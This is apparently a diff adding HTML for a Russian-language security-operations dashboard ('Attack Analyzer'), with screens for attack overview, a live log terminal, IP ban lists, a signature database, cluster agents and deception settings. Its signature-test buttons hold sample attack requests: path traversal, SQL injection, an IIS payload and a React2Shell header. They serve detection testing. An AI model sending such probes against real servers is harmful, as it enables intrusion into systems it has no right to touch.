+          <button class="btn sm ghost" id="btnQuickDemo" style="color:var(--teal);">⚡ Мгновенный демо-вход</button>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ======================== APP COMMAND CENTER ======================== -->
+  <div id="appView" class="hidden">
+    <aside class="sidebar">
+      <div class="sb-brand">
+        <div class="sb-icon">🛡️</div>
+        <div>
+          <strong>Attack Analyzer</strong>
+          <small>Liquid Stealth SOC v2</small>
+        </div>
+      </div>
+
+      <nav class="nav-list">
+        <button class="nav-item active" data-screen="overview">
+          <span class="ni-left"><span>◉</span><span>Overview</span></span>
+          <span class="nav-count crit" id="navVipCount">8</span>
+        </button>
+        <button class="nav-item" data-screen="terminal">
+          <span class="ni-left"><span>▸</span><span>Live Terminal</span></span>
+          <span class="nav-count teal">LIVE</span>
+        </button>
+        <button class="nav-item" data-screen="ipsets">
+          <span class="ni-left"><span>⊘</span><span>IP / CIDR Sets</span></span>
+          <span class="nav-count" id="navBanCount">50,744</span>
+        </button>
+        <button class="nav-item" data-screen="signatures">
+          <span class="ni-left"><span>❖</span><span>Signature DB</span></span>
+          <span class="nav-count">5,420</span>
+        </button>
+        <button class="nav-item" data-screen="cluster">
+          <span class="ni-left"><span>◈</span><span>Cluster &amp; Agents</span></span>
+          <span class="nav-count teal" id="navAgentCount">3/3</span>
+        </button>
+        <button class="nav-item" data-screen="deception">
+          <span class="ni-left"><span>⚙</span><span>Deception &amp; Config</span></span>
+        </button>
+      </nav>
+
+      <div class="sidebar-foot">
+        <div class="pill" style="justify-content:space-between;">
+          <span style="display:flex;align-items:center;gap:6px;"><span class="dot teal"></span><span>nftables O(1)</span></span>
+          <span class="mono" style="color:var(--teal);">4.2ms</span>
+        </div>
+        <div class="user-chip">
+          <div>
+            <div style="font-weight:700;font-size:12.5px;" id="activeUserName">secops</div>
+            <div class="dim mono" style="font-size:10.5px;">Admin • Full Access</div>
+          </div>
+          <button class="btn xs danger" id="btnLogout" title="Выйти на экран авторизации">Выйти</button>
+        </div>
+      </div>
+    </aside>
+
+    <div class="main">
+      <header class="topbar">
+        <div class="topbar-left">
+          <h1 class="page-title" id="screenTitle">Threat Command Overview</h1>
+          <button class="posture-btn" id="btnPosture" title="Кликните, чтобы смоделировать режим UNDER ATTACK (Smokescreen DDoS)">
+            <span class="dot teal" id="postureDot"></span>
+            <span id="postureLabel">POSTURE: CALM</span>
+          </button>
+        </div>
+        <div class="topbar-right">
+          <span class="pill"><span class="dot teal"></span><span>SSE Live (14ms)</span></span>
+          <span class="pill mono">Bundle v2026.12.23</span>
+          <button class="btn sm primary" id="btnOpenSim">🧪 Симулятор атак</button>
+        </div>
+      </header>
+
+      <main class="content">
+        <!-- ==================== 1. OVERVIEW ==================== -->
+        <section class="screen active" id="screen-overview">
+          <div class="kpi-grid">
+            <div class="kpi rose">
+              <div class="k-head"><span>Active Bans</span><span class="badge b-crit">nftables</span></div>
+              <div class="k-val" id="kpiBans">148</div>
+              <div class="k-sub"><span id="kpiCidrSub">12 CIDR</span> • 136 IPv4/v6</div>
+              <svg class="spark" viewBox="0 0 120 24"><polyline fill="none" stroke="#fb7185" stroke-width="2" points="0,20 18,17 36,18 54,12 72,14 90,7 108,9 120,4"/></svg>
+            </div>
+            <div class="kpi sky">
+              <div class="k-head"><span>Kernel Drops</span><span class="mono">O(1)</span></div>
+              <div class="k-val" id="kpiDrops">42,918</div>
+              <div class="k-sub" id="kpiPps">~310 pps blocked</div>
+              <svg class="spark" viewBox="0 0 120 24"><polyline fill="none" stroke="#38bdf8" stroke-width="2" points="0,19 20,15 40,16 60,11 80,13 100,8 120,6"/></svg>
+            </div>
+            <div class="kpi violet">
+              <div class="k-head"><span>VIP Incidents</span><span class="badge b-kev">Protected</span></div>
+              <div class="k-val" id="kpiVip">3</div>
+              <div class="k-sub">Immune to DDoS eviction</div>
+              <svg class="spark" viewBox="0 0 120 24"><polyline fill="none" stroke="#a78bfa" stroke-width="2" points="0,21 25,21 45,14 65,14 85,8 105,8 120,5"/></svg>
+            </div>
+            <div class="kpi teal">
+              <div class="k-head"><span>Cluster Nodes</span><span class="mono">Local-First</span></div>
+              <div class="k-val" id="kpiNodes">3 / 3</div>
+              <div class="k-sub">Delta sync seq #4821</div>
+              <svg class="spark" viewBox="0 0 120 24"><polyline fill="none" stroke="#00d4aa" stroke-width="2" points="0,12 24,12 48,11 72,12 96,11 120,12"/></svg>
+            </div>
+            <div class="kpi amber">
+              <div class="k-head"><span>Signature DB</span><span class="mono">SIMD</span></div>
+              <div class="k-val">5,420</div>
+              <div class="k-sub">1,280 CISA KEV • 0.04ms</div>
+              <svg class="spark" viewBox="0 0 120 24"><polyline fill="none" stroke="#f59e0b" stroke-width="2" points="0,16 30,15 60,12 90,10 120,7"/></svg>
+            </div>
+          </div>
+
+          <div class="wave-banner" id="waveBanner">
+            <div style="display:flex;align-items:center;gap:12px;">
+              <span style="font-size:22px;">🌊</span>
+              <div>
+                <div style="font-weight:800;" id="waveTitle">Импортирован реальный лог атаки: bot-net.ipset.txt (50,804 IPv4 • пик 22–23 дек 2026)</div>
+                <div class="muted" style="font-size:12px;" id="waveSub">47,345 IP (93.2%) за 48ч • 38,260 PMM Traversal • 4,050 SQLi • 2,751 Flash-Call • <strong style="color:var(--teal);">74 IP из 203.0.113.0/24 защищены Whitelist</strong></div>
+              </div>
+            </div>
+            <div style="display:flex;gap:8px;">
+              <button class="btn sm amber" id="btnToggleAttack2">⚡ Тест Smokescreen DDoS</button>
+              <button class="btn sm" data-goto="terminal">Открыть терминал →</button>
+            </div>
+          </div>
+
+          <!-- Real Log Forensic Breakdown (bot-net.ipset.txt) -->
+          <div class="card" id="logBreakdownCard">
+            <div class="card-head">
+              <div>
+                <h2 style="margin-bottom:3px;">📄 Разбор реального лога атаки: <span class="mono" style="color:var(--teal);">bot-net.ipset.txt</span></h2>
+                <div class="muted" style="font-size:11.5px;"><strong>50,804</strong> уникальных IPv4 • Пик: <strong>22–23 Dec 2026</strong> (47,345 IP = 93.2%) • Методы: <code>POST 43,586</code> / <code>GET 7,150</code> / <code>CONNECT 32</code> • Статусы: <code>200 (20,631)</code>, <code>500 (1,869)</code>, <code>400 (1,756)</code>, <code>401 (200)</code></div>
+              </div>
+              <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+                <span class="badge b-teal">74 Whitelist Saved (203.0.113.0/24)</span>
+                <span class="badge b-crit">98%+ Spec Recall</span>
+                <button class="btn xs" id="btnFilterRealLog">Показать в терминале →</button>
+              </div>
+            </div>
+            <div id="logBreakdownGrid" style="display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:10px;"></div>
+          </div>
+
+          <div class="grid-2">
+            <!-- Interactive Cluster Map -->
+            <div class="card" style="margin-bottom:0;">
+              <div class="card-head">
+                <h2>◈ Живая топология кластера (Agent + Central Server)</h2>
+                <span class="pill mono" id="mapFilterHint">Фильтр: Все ноды</span>
+              </div>
+              <div class="cluster-map-wrap">
+                <svg viewBox="0 0 640 265" id="clusterSvg">
+                  <defs>
+                    <linearGradient id="gCyan" x1="0" y1="0" x2="0" y2="1">
+                      <stop offset="0%" stop-color="#38bdf8"/>
+                      <stop offset="100%" stop-color="#00d4aa"/>
+                    </linearGradient>
+                    <filter id="glow">
+                      <feGaussianBlur stdDeviation="3.5" result="blur"/>
+                      <feMerge><feMergeNode in="blur"/><feMergeNode in="SourceGraphic"/></feMerge>
+                    </filter>
+                  </defs>
+                  <!-- Conduits -->
+                  <path d="M125 84 C125 145, 300 132, 310 176" fill="none" stroke="rgba(56,189,248,0.28)" stroke-width="3"/>
+                  <path d="M320 84 L320 176" fill="none" stroke="rgba(0,212,170,0.32)" stroke-width="3"/>
+                  <path d="M515 84 C515 145, 340 132, 330 176" fill="none" stroke="rgba(56,189,248,0.28)" stroke-width="3"/>
+                  <!-- Animated flows -->
+                  <path class="flow-line" d="M125 84 C125 145, 300 132, 310 176" fill="none" stroke="#38bdf8" stroke-width="2.5" filter="url(#glow)"/>
+                  <path class="flow-line" d="M320 84 L320 176" fill="none" stroke="#00d4aa" stroke-width="2.5" filter="url(#glow)"/>
+                  <path class="flow-line" d="M515 84 C515 145, 340 132, 330 176" fill="none" stroke="#38bdf8" stroke-width="2.5" filter="url(#glow)"/>
+
+                  <!-- Edge Node 1 -->
+                  <g class="map-node" data-node="edge-eu-1">
+                    <rect id="svgNode1" x="45" y="18" width="160" height="66" rx="13" fill="rgba(15,23,42,0.92)" stroke="#00d4aa" stroke-width="1.6"/>
+                    <circle id="svgDot1" cx="65" cy="40" r="5" fill="#00d4aa" filter="url(#glow)"/>
+                    <text x="78" y="44" fill="#f8fafc" font-size="13" font-weight="700" font-family="ui-monospace,monospace">edge-eu-1</text>
+                    <text x="60" y="66" fill="#94a3b8" font-size="10.5" font-family="ui-monospace,monospace">AF_PACKET • nftables</text>
+                  </g>
+                  <!-- Edge Node 2 -->
+                  <g class="map-node" data-node="edge-us-2">
+                    <rect id="svgNode2" x="240" y="18" width="160" height="66" rx="13" fill="rgba(15,23,42,0.92)" stroke="#00d4aa" stroke-width="1.6"/>
+                    <circle id="svgDot2" cx="260" cy="40" r="5" fill="#00d4aa" filter="url(#glow)"/>
+                    <text x="273" y="44" fill="#f8fafc" font-size="13" font-weight="700" font-family="ui-monospace,monospace">edge-us-2</text>
+                    <text x="255" y="66" fill="#94a3b8" font-size="10.5" font-family="ui-monospace,monospace">UDP DPI • Decoy Ports</text>
+                  </g>
+                  <!-- Edge Node 3 -->
+                  <g class="map-node" data-node="web-prod-1">
+                    <rect id="svgNode3" x="435" y="18" width="160" height="66" rx="13" fill="rgba(15,23,42,0.92)" stroke="#00d4aa" stroke-width="1.6"/>
+                    <circle id="svgDot3" cx="455" cy="40" r="5" fill="#00d4aa" filter="url(#glow)"/>
+                    <text x="468" y="44" fill="#f8fafc" font-size="13" font-weight="700" font-family="ui-monospace,monospace">web-prod-1</text>
+                    <text x="450" y="66" fill="#94a3b8" font-size="10.5" font-family="ui-monospace,monospace">Nginx Mirror • SIMD</text>
+                  </g>
+
+                  <!-- Central Control Plane -->
+                  <g class="map-node" data-node="all">
+                    <rect x="175" y="176" width="290" height="74" rx="16" fill="rgba(12,22,40,0.96)" stroke="url(#gCyan)" stroke-width="2" filter="url(#glow)"/>
+                    <text x="320" y="205" text-anchor="middle" fill="#ffffff" font-size="14" font-weight="800" font-family="system-ui,sans-serif">CENTRAL CONTROL PLANE</text>
+                    <text x="320" y="226" text-anchor="middle" fill="#38bdf8" font-size="11" font-weight="600" font-family="ui-monospace,monospace">CISA KEV • NUCLEI • DELTA SYNC</text>
+                    <text x="320" y="242" text-anchor="middle" fill="#00d4aa" font-size="10" font-family="ui-monospace,monospace">1 ATTACK BLOCKED → ALL NODES PROTECTED</text>
+                  </g>
+                </svg>
+              </div>
+              <div style="display:flex;justify-content:space-between;align-items:center;margin-top:10px;font-size:12px;" class="muted">
+                <span>Кликните по ноде для фильтрации VIP-инцидентов (клик по Центру сбрасывает)</span>
+                <span class="mono" style="color:var(--teal);">Local-First Autonomy ✓</span>
+              </div>
+            </div>
+
+            <!-- VIP Critical Incidents Lane -->
+            <div class="card vip" style="margin-bottom:0;">
+              <div class="card-head">
+                <h2>🔴 VIP Critical Incidents <span class="badge b-kev">Anti-Eviction</span></h2>
+                <span class="muted" style="font-size:11.5px;">Клик → Forensic Inspector</span>
+              </div>
+              <div class="inc-list" id="vipList"></div>
+            </div>
+          </div>
+
+          <!-- Global Threat Origin Map (Real lon/lat World Map + NetFlow v5/v9/IPFIX Collectors) -->
+          <div class="card" style="margin-top:16px;">
+            <div class="card-head">
+              <div>
+                <h2 style="margin-bottom:3px;">🌍 Карта атакующих по странам (<span class="mono" style="color:var(--sky);">NetFlow v5/v9/IPFIX • src_country</span>)</h2>
+                <div class="muted" style="font-size:11.5px;">Поток данных: <strong>NetFlow v5 / v9 / IPFIX коллектор (UDP :2055 / :4739)</strong> + обогащение <code>src_country</code> &amp; <code>src_as</code> (IPFIX Enterprise IE / локальный MaxMind MMDB)</div>
+              </div>
+              <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+                <span class="pill mono" id="geoFilterPill">Страна: Все</span>
+                <button class="btn xs" id="btnGeoReset">Сбросить фильтр</button>
+              </div>
+            </div>
+
+            <!-- Live NetFlow Collectors Strip -->
+            <div style="display:flex;flex-wrap:wrap;gap:8px;margin-bottom:12px;">
+              <span class="pill mono"><span class="dot teal"></span><span>mikrotik-gw-01 • NetFlow v9 :2055 • <strong style="color:var(--sky);" id="nfFlow1">4,280</strong> flows/s</span></span>
+              <span class="pill mono"><span class="dot teal"></span><span>core-router-nl • IPFIX RFC 7011 :4739 • <strong style="color:var(--sky);" id="nfFlow2">6,910</strong> flows/s</span></span>
+              <span class="pill mono"><span class="dot teal"></span><span>obwg-edge-eu • NetFlow v5 :2055 • <strong style="color:var(--sky);" id="nfFlow3">2,140</strong> flows/s</span></span>
+            </div>
+
+            <div class="geo-grid">
+              <div class="geo-map-wrap">
+                <svg viewBox="0 0 1000 500" id="worldMapSvg" style="height:345px;">
+                  <defs>
+                    <filter id="geoGlow">
+                      <feGaussianBlur stdDeviation="2.8" result="blur"/>
+                      <feMerge><feMergeNode in="blur"/><feMergeNode in="SourceGraphic"/></feMerge>
+                    </filter>
+                    <linearGradient id="landFill" x1="0" y1="0" x2="0" y2="1">
+                      <stop offset="0%" stop-color="#192a46"/>
+                      <stop offset="100%" stop-color="#101c33"/>
+                    </linearGradient>
+                  </defs>
+                  <!-- Equirectangular lat/lon graticule -->
+                  <g id="worldGridLayer"></g>
+                  <!-- Accurate Geographic Coastlines (rendered via lon/lat projection) -->
+                  <g id="worldLandLayer" fill="url(#landFill)" stroke="rgba(56,189,248,0.34)" stroke-width="1.05" stroke-linejoin="round"></g>
+                  <!-- Dynamic NetFlow Attack Arcs -->
+                  <g id="worldArcsLayer"></g>
+                  <!-- Protected Edge Hubs (real lon/lat projected) -->
+                  <g id="worldHubsLayer" filter="url(#geoGlow)"></g>
+                  <!-- Dynamic Country Attack Markers -->
+                  <g id="worldMarkersLayer"></g>
+                </svg>
+                <div class="geo-tooltip" id="geoHoverInfo">
+                  <span style="display:inline-flex;align-items:center;gap:5px;"><span class="dot rose"></span>Critical CVE / DDoS Flow</span>
+                  <span style="display:inline-flex;align-items:center;gap:5px;"><span class="dot amber"></span>Port Scan / DPI Flow</span>
+                  <span style="display:inline-flex;align-items:center;gap:5px;"><span class="dot teal"></span>NetFlow Edge Collectors</span>
+                  <span class="dim">• Наведите на страну для деталей ASN/NetFlow</span>
+                </div>
+              </div>
+
+              <div>
+                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;">
+                  <strong style="font-size:12.5px;">Топ стран из NetFlow (<span class="mono" style="color:var(--sky);">src_country</span>)</strong>
+                  <span class="dim" style="font-size:11px;">Клик = фильтр • Policy</span>
+                </div>
+                <div class="country-list" id="countryList" style="max-height:362px;"></div>
+              </div>
+            </div>
+          </div>
+
+          <!-- Quick Attack Simulator Strip -->
+          <div class="card" style="margin-top:16px;">
+            <div class="card-head">
+              <h2>🧪 Быстрый симулятор атак (живая проверка кластера и VIP-канала)</h2>
+              <span class="muted" style="font-size:12px;">Событие сразу попадёт в VIP-ленту, Live Terminal и бан-лист</span>
+            </div>
+            <div class="sim-row">
+              <button class="btn sm danger" data-sim="nemesiis">🚨 NemesIIS (CVE-2026-142748)</button>
+              <button class="btn sm danger" data-sim="pmm">🧬 Percona PMM (CVE-2023-34409)</button>
+              <button class="btn sm danger" data-sim="react2shell">⚡ React2Shell (CVE-2025-55182)</button>
+              <button class="btn sm danger" data-sim="log4shell">🔥 Log4Shell JNDI</button>
+              <button class="btn sm amber" data-sim="flashcall">📞 Flash-Call / OTP Abuse</button>
+              <button class="btn sm amber" data-sim="dpi_udp">📡 UDP 148B DPI Probe</button>
+              <button class="btn sm" style="border-color:rgba(167,139,250,.45);color:#ddd6fe;" data-sim="honeytoken">🍯 Canary Honeytoken «root»</button>
+              <button class="btn sm primary" data-sim="smokescreen">🌊 Smokescreen DDoS + Hidden Exploit</button>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== 2. LIVE TERMINAL ==================== -->
+        <section class="screen" id="screen-terminal">
+          <div class="toolbar">
+            <input id="termSearch" class="input mono" placeholder="Поиск по IP, CVE, пути, сигнатуре..." style="flex:1;min-width:220px;" />
+            <select id="termProto">
+              <option value="">Все протоколы</option>
+              <option value="HTTP">HTTP</option>
+              <option value="BEHAVIOR">BEHAVIOR (OTP/Brute)</option>
+              <option value="UDP">UDP</option>
+              <option value="TCP">TCP / TLS JA3</option>
+              <option value="L4">L4 Scan / DDoS</option>
+              <option value="AUTH">AUTH / Canary</option>
+            </select>
+            <select id="termNode">
+              <option value="">Все ноды</option>
+              <option value="edge-eu-1">edge-eu-1</option>
+              <option value="edge-us-2">edge-us-2</option>
+              <option value="web-prod-1">web-prod-1</option>
+            </select>
+            <select id="termCountry">
+              <option value="">Все страны (src_country)</option>
+              <option value="CN">🇨🇳 CN</option>
+              <option value="US">🇺🇸 US</option>
+              <option value="NL">🇳🇱 NL</option>
+              <option value="DE">🇩🇪 DE</option>
+              <option value="BR">🇧🇷 BR</option>
+              <option value="SG">🇸🇬 SG</option>
+              <option value="IN">🇮🇳 IN</option>
+              <option value="VN">🇻🇳 VN</option>
+              <option value="LOG">📄 LOG (bot-net.ipset.txt)</option>
+              <option value="RU">🇷🇺 RU</option>
+            </select>
+            <button class="btn sm" id="btnTermPause">⏸ Пауза</button>
+            <button class="btn sm danger" id="btnTermClear">Очистить</button>
+          </div>
+
+          <div class="term-shell">
+            <div class="term-bar">
+              <div style="display:flex;align-items:center;gap:12px;">
+                <div class="term-dots">
+                  <span style="background:#fb7185;"></span>
+                  <span style="background:#f59e0b;"></span>
+                  <span style="background:#00d4aa;"></span>
+                </div>
+                <span class="mono muted" style="font-size:12px;">root@control-eu-01 — tail -f cluster://attack-analyzer (SSE Stream)</span>
+              </div>
+              <span class="pill" id="termLivePill"><span class="dot teal"></span><span>Streaming</span></span>
+            </div>
+            <div class="term-body" id="termBody"></div>
+          </div>
+          <div class="muted" style="margin-top:8px;font-size:12px;">Кликните по любой строке лога, чтобы открыть правую шторку <strong>Deep Forensic Inspector</strong> с CVE, подсветкой payload и действиями в 1 клик.</div>
+        </section>
+
+        <!-- ==================== 3. IP / CIDR SETS ==================== -->
+        <section class="screen" id="screen-ipsets">
+          <div class="subtabs">
+            <button class="subtab active" data-ipset-tab="blacklist">⛔ Active Blacklist (@blocked_v4 / v6)</button>
+            <button class="subtab" data-ipset-tab="feeds">🌐 Threat IP Feeds</button>
+            <button class="subtab" data-ipset-tab="whitelist">🔒 Whitelist &amp; Trusted</button>
+          </div>
+
+          <!-- Blacklist subtab -->
+          <div id="ipset-blacklist">
+            <div class="card">
+              <div class="card-head">
+                <h2>Пакетная блокировка списком IP / CIDR (Batch `nft -f -`)</h2>
+                <span class="badge b-teal">O(1) Kernel Hash + Interval Set</span>
+              </div>
+              <div class="grid-2-eq" style="margin-bottom:0;">
+                <div>
+                  <textarea id="batchInput" rows="4" class="mono" style="width:100%;" placeholder="По одному IP или CIDR на строку:&#10;198.51.100.0/24&#10;45.155.205.88&#10;203.0.113.128.5 (будет защищён Whitelist)"></textarea>
+                </div>
+                <div style="display:flex;flex-direction:column;justify-content:space-between;gap:10px;">
+                  <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                    <input id="batchReason" class="input" placeholder="Причина блокировки" value="Manual cluster threat list" style="flex:1;" />
+                    <input id="batchDur" class="input mono" type="number" value="3600" style="width:120px;" title="Секунды (0 = навсегда)" />
+                  </div>
+                  <div class="pill" id="batchPreview" style="justify-content:space-between;">
+                    <span>Превью проверки Whitelist: введите IP или CIDR</span>
+                  </div>
+                  <button class="btn danger" id="btnApplyBatch">⛔ Заблокировать списком на всём кластере</button>
+                </div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head">
+                <h2>Активные IP и подсети CIDR в `@blocked_v4` (<span id="banTableCount">0</span>)</h2>
+                <input id="banSearch" class="input mono" placeholder="Фильтр по IP/CIDR/причине..." style="width:240px;" />
+              </div>
+              <div class="table-wrap">
+                <table>
+                  <thead><tr><th>IP / CIDR</th><th>src_country</th><th>Тип</th><th>Источник</th><th>Причина</th><th>TTL</th><th></th></tr></thead>
+                  <tbody id="banTableBody"></tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+
+          <!-- Threat Feeds subtab -->
+          <div id="ipset-feeds" class="hidden">
+            <div class="card">
+              <div class="card-head">
+                <h2>Внешние списки репутации IP/CIDR (загружаются Центральным сервером)</h2>
+                <button class="btn sm primary" id="btnRefreshFeeds">↻ Обновить все фиды</button>
+              </div>
+              <div class="table-wrap">
+                <table>
+                  <thead><tr><th>Вкл</th><th>Фид</th><th>Префиксов / IP</th><th>Режим</th><th>Обновлён</th></tr></thead>
+                  <tbody id="feedsTableBody"></tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+
+          <!-- Whitelist subtab -->
+          <div id="ipset-whitelist" class="hidden">
+            <div class="card">
+              <div class="card-head">
+                <h2>Ненарушаемый Whitelist (`@whitelist_v4` стоит первым перед `drop`)</h2>
+                <span class="badge b-teal">Anti-Poisoning Guard</span>
+              </div>
+              <div class="table-wrap">
+                <table>
+                  <thead><tr><th>CIDR / IP</th><th>Категория</th><th>Защита</th><th>Описание</th></tr></thead>
+                  <tbody>
+                    <tr><td class="mono">127.0.0.0/8, ::1</td><td><span class="badge b-teal">System</span></td><td>🔒 Неизменяемо</td><td>Loopback-интерфейс сервера</td></tr>
+                    <tr><td class="mono">10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16</td><td><span class="badge b-teal">RFC 1918</span></td><td>🔒 Неизменяемо</td><td>Локальные сети и внутренние VPN-туннели</td></tr>
+                    <tr><td class="mono" style="color:var(--teal);font-weight:700;">203.0.113.0/24</td><td><span class="badge b-med">Operator</span></td><td>🔒 Защищено</td><td>Операторская подсеть исключений — <strong>74 IP спасены при импорте bot-net.ipset.txt</strong> (вкл. Grafana admin <code>203.0.113.40</code>)</td></tr>
+                    <tr><td class="mono">10.0.0.1, 192.0.2.21, 192.0.2.22</td><td><span class="badge b-viol">Cluster Auto</span></td><td>🔒 Авто-синк</td><td>Автоматический Whitelist всех активных агентов кластера</td></tr>
+                  </tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== 4. SIGNATURE DB ==================== -->
+        <section class="screen" id="screen-signatures">
+          <div class="card">
+            <div class="card-head">
+              <div>
+                <h2 style="margin-bottom:4px;">❖ Единая база сигнатур эксплойтов (`002-exploit-signature-db`)</h2>
+                <div class="mono muted" style="font-size:11.5px;">Bundle v2026.12.23-01 • SHA-256: 9f4e2a18...c81a • 3/3 Agents Synced • Zero-ReDoS DFA</div>
+              </div>
+              <div style="display:flex;gap:8px;flex-wrap:wrap;">
+                <button class="btn sm" id="btnSigReload">↻ Hot-Reload Bundle</button>
+                <button class="btn sm primary" id="btnOpenCustomSig">+ Custom Rule</button>
+              </div>
+            </div>
+
+            <!-- Interactive Signature Playground -->
+            <div style="background:rgba(8,13,23,0.75);border:1px solid var(--border);border-radius:13px;padding:14px;margin-bottom:16px;">
+              <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;flex-wrap:wrap;gap:8px;">
+                <strong style="font-size:13px;">🔬 Signature Playground (тест произвольного запроса / payload против SIMD-индекса)</strong>
+                <div style="display:flex;gap:6px;flex-wrap:wrap;">
+                  <button class="btn xs" data-pg="GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub HTTP/1.1">NemesIIS</button>
+                  <button class="btn xs" data-pg="POST /graph/%2e%2e/v1/management/Actions/Get HTTP/1.1">Percona PMM</button>
+                  <button class="btn xs" data-pg="GET /pay_systems/arbital/sberbank?number=115296%27+AND+EXTRACTVALUE(1,2) HTTP/1.1">SQLi</button>
+                  <button class="btn xs" data-pg="GET /config.php.bak HTTP/1.1">.php.bak</button>
+                  <button class="btn xs" data-pg="CONNECT example.com:443 HTTP/1.1">CONNECT</button>
+                  <button class="btn xs" data-pg="POST / HTTP/1.1\nNext-Action: 40a1b2c3">React2Shell</button>
+                  <button class="btn xs" data-pg="GET /org/repo/src/main/index.php HTTP/1.1">Git /src/ (Safe)</button>
+                </div>
+              </div>
+              <div style="display:flex;gap:10px;flex-wrap:wrap;">
+                <input id="pgInput" class="input mono" style="flex:1;min-width:260px;" value="POST / HTTP/1.1  Next-Action: 40a1b2c3" />
+                <button class="btn primary sm" id="btnPgRun">▶ Проверить в SIMD</button>
+              </div>
+              <div id="pgResult" style="margin-top:10px;font-size:12.5px;"></div>
+            </div>
+
+            <div class="toolbar">
+              <input id="sigSearch" class="input mono" placeholder="Поиск по CVE, ID, названию..." style="flex:1;min-width:200px;" />
+              <select id="sigSource">
+                <option value="">Все источники</option>
+                <option value="CISA KEV">CISA KEV</option>
+                <option value="Nuclei">Nuclei</option>
+                <option value="OWASP CRS">OWASP CRS</option>
+                <option value="ET Open">ET Open</option>
+                <option value="Built-in">Built-in</option>
+                <option value="Custom">Custom</option>
+              </select>
+              <select id="sigProto">
+                <option value="">Все протоколы</option>
+                <option value="HTTP">HTTP</option>
+                <option value="BEHAVIOR">BEHAVIOR</option>
+                <option value="TCP">TCP</option>
+                <option value="UDP">UDP</option>
+                <option value="L4">L4</option>
+              </select>
+            </div>
+
+            <div class="table-wrap">
+              <table>
+                <thead><tr><th>ID / CVE</th><th>Протокол</th><th>Источник</th><th>Название и паттерн</th><th>Lane</th><th>Режим реакции</th></tr></thead>
+                <tbody id="sigTableBody"></tbody>
+              </table>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== 5. CLUSTER & AGENTS ==================== -->
+        <section class="screen" id="screen-cluster">
+          <div class="card">
+            <div class="card-head">
+              <h2>◈ Зарегистрированные Edge-агенты (`003-agent-server-cluster`)</h2>
+              <button class="btn primary sm" id="btnOpenAddAgent">+ Connect Edge Agent</button>
+            </div>
+            <div class="agent-grid" id="agentGrid"></div>
+          </div>
+        </section>
+
+        <!-- ==================== 6. DECEPTION & SETTINGS ==================== -->
+        <section class="screen" id="screen-deception">
+          <div class="grid-2-eq">
+            <div class="card">
+              <div class="card-head"><h2>🕸 Active Deception &amp; UDP/TCP Приманки</h2></div>
+              <div class="form-group">
+                <label><span>Режим UDP-мимикрии (Anti-Amplification)</span></label>
+                <select id="setMimic" style="width:100%;">
+                  <option value="quic_h3" selected>quic_h3 (RFC 9000 Version Negotiation)</option>
+                  <option value="dns_refused">dns_refused (RFC 1035 RCODE=5)</option>
+                  <option value="sip_404">sip_404 (SIP/2.0 404 Not Found)</option>
+                  <option value="silent">silent (Тихий сброс)</option>
+                </select>
+              </div>
+              <div class="form-group">
+                <label><span>HTTP Tarpit Delay (мс)</span><span class="mono" id="tarpitVal">1200 ms</span></label>
+                <input type="range" min="0" max="2000" step="100" value="1200" id="setTarpit" style="width:100%;accent-color:var(--teal);" />
+              </div>
+              <div class="form-group">
+                <label><span>TCP Decoy Ports (0% False Positives)</span></label>
+                <input class="input mono" value="23, 2375, 3306, 3389, 6379" />
+              </div>
+              <div class="form-group">
+                <label><span>UDP Decoy Ports</span></label>
+                <input class="input mono" value="161, 5060, 11211, 51821" />
+              </div>
+              <div class="form-group">
+                <label><span>Canary Honeytoken логины</span></label>
+                <input class="input mono" value="root, admin_backup, support, test_vpn, superadmin_old" />
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head"><h2>🔔 Telegram Dual-Lane &amp; Anti-Smokescreen</h2></div>
+              <div style="display:flex;flex-direction:column;gap:12px;margin-bottom:16px;">
+                <label class="toggle"><input type="checkbox" checked /> VIP-канал: мгновенные алерты для Critical / CISA KEV / Smokescreen</label>
+                <label class="toggle"><input type="checkbox" checked /> DDoS Summary: сводка волн не чаще 1 раза в 60 сек (без спама)</label>
+                <label class="toggle"><input type="checkbox" checked /> Авто-переход в режим UNDER_ATTACK (Count-Min Sketch)</label>
+                <label class="toggle"><input type="checkbox" /> Авто-агрегация /24 подсети при ≥ 12 атакующих IP за 60 сек</label>
+              </div>
+              <div class="form-group">
+                <label><span>Telegram Admin Chat ID</span></label>
+                <input class="input mono" value="-1002389140821" />
+              </div>
+              <div style="display:flex;gap:10px;margin-top:14px;">
+                <button class="btn primary" id="btnSaveSettings">💾 Сохранить конфигурацию</button>
+                <button class="btn" id="btnTestTg">📨 Тест Telegram-алерта</button>
+              </div>
+            </div>
+          </div>
+        </section>
+      </main>
+    </div>
+  </div>
+
+  <!-- ======================== FORENSIC DRAWER ======================== -->
+  <div class="drawer-backdrop" id="drawerBg"></div>
+  <aside class="drawer" id="forensicDrawer">
+    <div class="drawer-head">
+      <div>
+        <strong style="font-size:15px;">🔍 Deep Forensic Inspector</strong>
+        <div class="mono muted" style="font-size:11px;" id="drId">atk_001541_992</div>
+      </div>
+      <button class="btn sm ghost" id="btnCloseDrawer">✕</button>
+    </div>
+    <div class="drawer-body" id="drawerBody"></div>
+    <div class="drawer-foot">
+      <button class="btn sm danger" id="drBanIp">⛔ Ban IP</button>
+      <button class="btn sm danger" id="drBanCidr">⛔ Ban /24 CIDR</button>
+      <button class="btn sm" id="drAuditRule">👁 Rule → Audit</button>
+      <button class="btn sm" id="drWhitelist">🔒 Whitelist</button>
+    </div>
+  </aside>
+
+  <!-- ======================== MODAL: CONNECT AGENT ======================== -->
+  <div class="modal-backdrop" id="agentModal">
+    <div class="modal">
+      <div class="card-head">
+        <h2>◈ Подключить новый Edge-агент</h2>
+        <button class="btn sm ghost" data-close-modal="agentModal">✕</button>
+      </div>
